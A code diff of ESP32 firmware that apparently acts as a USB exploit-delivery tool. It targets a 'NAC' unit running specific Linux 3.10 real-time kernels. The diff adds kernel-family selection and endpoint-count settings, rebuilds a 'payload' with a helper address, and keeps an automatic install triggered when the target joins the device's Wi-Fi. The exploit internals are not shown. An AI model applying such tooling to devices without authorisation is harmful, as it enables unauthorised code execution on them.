-            "nac     : %s%s  ssh:%s\n"
+            "nac     : %s%s  kernel:%s  arch:%s\n"
             "proxy   : %s\nsta     : %s\n"
             "boot    : #%u  this reset: %s  previous: %s\n"
             "fw      : v%s  slot: %s\n"
             "heap    : %u B free, %u B min-ever",
-            (unsigned) g_helper, (unsigned) g_view.file_len,
+            g_combo, g_combo ? "3.10.53-rt56 bulk-IN" : "3.10.17-rt12 int-IN",
+            (unsigned) g_helper, g_nac_eps, g_nac_eps4,
+            (unsigned) g_view.file_len,
             (unsigned) g_view.cfg_len,
             s_cfg_cb_calls < NAC_SERVE_CALLS ? "yes" : "spent",
             (unsigned) s_cfg_cb_calls, NAC_SERVE_CALLS,
@@ -1054,6 +1227,7 @@ static void nac_exec(const char *line, char *out, size_t outsz)
             (unsigned) NAC_KIT_LEN,
             g_nac_ip[0] ? g_nac_ip : "-",
             g_nac_mac_set ? (g_nac_on ? "  (on the AP)" : "  (left)") : "",
+            g_nac_kernel[0] ? g_nac_kernel : "?",
             g_nac_arch[0] ? g_nac_arch : "?",
             g_px_sock >= 0 ? g_px_host : "off",
             g_sta_on ? "on" : "off",
@@ -1119,7 +1293,40 @@ static void nac_exec(const char *line, char *out, size_t outsz)
             const char *err = payload_build();
             if (err) RET("helper: %s", err);
             else { helper_nvs_save(g_helper); RET("helper: 0x%08x (rebuilt)", (unsigned) g_helper); }
-        } else RET("helper: 0x%08x", (unsigned) g_helper);
+        } else RET("helper: 0x%08x  eps: %u", (unsigned) g_helper, g_nac_eps);
+    } else if (!strcmp(kw, "eps")) {
+        if (rest[0]) {
+            unsigned n = (unsigned) strtoul(rest, NULL, 0);
+            if (n < 10 || n > 64) { RET("eps: need 10..64"); }
+            else {
+                if (g_combo) g_nac_eps4 = n; else g_nac_eps = n;
+                const char *err = payload_build();
+                if (err) RET("eps: %s", err);
+                else { helper_nvs_save(g_helper);
+                       RET("eps: %u on combo %d (rebuilt)", n, g_combo); }
+            }
+        } else RET("eps: combo0(3.10.17-rt12)=%u combo1(3.10.53-rt56)=%u  [active combo %d]",
+                   g_nac_eps, g_nac_eps4, g_combo);
+    } else if (!strcmp(kw, "family")) {
+        int c = (!strcmp(rest, "3_10_17") || !strcmp(rest, "w2") ||
+                 !strcmp(rest, "0")) ? 0
+              : (!strcmp(rest, "3_10_53") || !strcmp(rest, "w4") ||
+                 !strcmp(rest, "1")) ? 1 : -1;
+        if (c < 0) RET("family: combo %d (%s) - set with 'family 3_10_17' or "
+                       "'family 3_10_53'; installs cycle both until one answers",
+                       g_combo, g_combo ? "3.10.53-rt56 bulk-IN/26" : "3.10.17-rt12 int-IN");
+        else {
+            g_combo = c;
+            nvs_handle_t hc;
+            if (nvs_open("openmy", NVS_READWRITE, &hc) == ESP_OK) {
+                nvs_set_u8(hc, "combo", (uint8_t) c);
+                nvs_commit(hc); nvs_close(hc);
+            }
+            const char *err = payload_build();
+            if (err) RET("family: %s", err);
+            else RET("family: combo %d (%s) - payload rebuilt", c,
+                     c ? "3.10.53-rt56 bulk-IN" : "3.10.17-rt12 int-IN");
+        }
     } else if (!strcmp(kw, "proxy")) {
         if (!strcmp(rest, "off")) {
             g_px_sock = -1;
@@ -1270,7 +1477,7 @@ static esp_err_t h_api_get(httpd_req_t *r)
         "\"proxy\":\"%s\",\"sta\":%s,\"inst\":\"%s\",\"istep\":\"%s\","
         "\"kit\":%u,\"seq\":%u,\"boot\":%u,\"auto\":%s,\"fw\":\"%s\","
         "\"nacmac\":\"%s\",\"nacip\":\"%s\",\"nacon\":%s,\"arch\":\"%s\","
-        "\"slot\":\"%s\"",
+        "\"kernel\":\"%s\",\"slot\":\"%s\"",
 
         (unsigned)(g_view.dev[8] | g_view.dev[9] << 8),
         (unsigned)(g_view.dev[10] | g_view.dev[11] << 8),
@@ -1288,6 +1495,7 @@ static esp_err_t h_api_get(httpd_req_t *r)
         NAC_FW_VERSION,
         macs, g_nac_ip, g_nac_on ? "true" : "false",
         g_nac_arch[0] ? g_nac_arch : "?",
+        g_nac_kernel[0] ? g_nac_kernel : "?",
         boot_slot());
     n = strlen(js);
     snprintf(js + n, cap - n, ",\"log\":[");
@@ -1516,7 +1724,7 @@ static void auto_install_maybe(const uint8_t *mac, const esp_ip4_addr_t *ip)
     if (!cs) return;
     strcpy(cs, nip);
     g_auto_fired = true;
-    NLOG("auto-install: NAC (" MACSTR ") = %s [oui #%d %02x:%02x:%02x] -> launching",
+    NLOG("auto-install: NAC (" MACSTR ") = %s [oui #%d %02x:%02x:%02x] -> install",
          MAC2STR(mac), nip, oui, mac[0], mac[1], mac[2]);
     xTaskCreate(install_task, "inst", 8192, cs, 5, NULL);
 }
@@ -1550,7 +1758,14 @@ void app_main(void)
     if (nvs_open("openmy", NVS_READONLY, &nh) == ESP_OK) {
         uint32_t hp = 0;
         uint8_t au = 1;
+        uint32_t ep = 0, e4 = 0;
         if (nvs_get_u32(nh, "helper", &hp) == ESP_OK && hp) g_helper = hp;
+        if (nvs_get_u32(nh, "epsi", &ep) == ESP_OK && ep >= 10 && ep <= 64)
+            g_nac_eps = ep;
+        if (nvs_get_u32(nh, "eps4", &e4) == ESP_OK && e4 >= 10 && e4 <= 64)
+            g_nac_eps4 = e4;
+        uint8_t cb = 255;
+        if (nvs_get_u8(nh, "combo", &cb) == ESP_OK && cb <= 1) g_combo = cb;
         if (nvs_get_u8(nh, "auto", &au) == ESP_OK) g_auto = (au != 0);
         nvs_close(nh);
     }
@@ -1567,6 +1782,12 @@ void app_main(void)
     httpd_config_t hc = HTTPD_DEFAULT_CONFIG();
     hc.max_uri_handlers = 4;
     hc.stack_size = 6144;
+    /* link-flap hardening: when the NAC wifi leaves/joins, browser polls die
+       half-open and clog the socket pool - LRU purge evicts the stuck one
+       instead of stalling the UI. (Do NOT raise max_open_sockets here: this
+       sdkconfig's LWIP_MAX_SOCKETS caps it at 7; a larger value makes
+       httpd_start fail with ESP_ERR_INVALID_ARG -> abort -> boot loop.) */
+    hc.lru_purge_enable = true;
     httpd_handle_t hd = NULL;
     ESP_ERROR_CHECK(httpd_start(&hd, &hc));
 
@@ -1580,7 +1801,7 @@ void app_main(void)
         httpd_register_uri_handler(hd, &uris[i]);
 
     tinyusb_config_t tc = TINYUSB_DEFAULT_CONFIG();
-    tc.descriptor.device = g_view.dev;
+    tc.descriptor.device = (const tusb_desc_device_t *)g_view.dev;
     tc.descriptor.full_speed_config = g_view.cfg;
     esp_err_t te = tinyusb_driver_install(&tc);
     if (te != ESP_OK) NLOG("tusb: driver install FAILED: %d", (int) te);
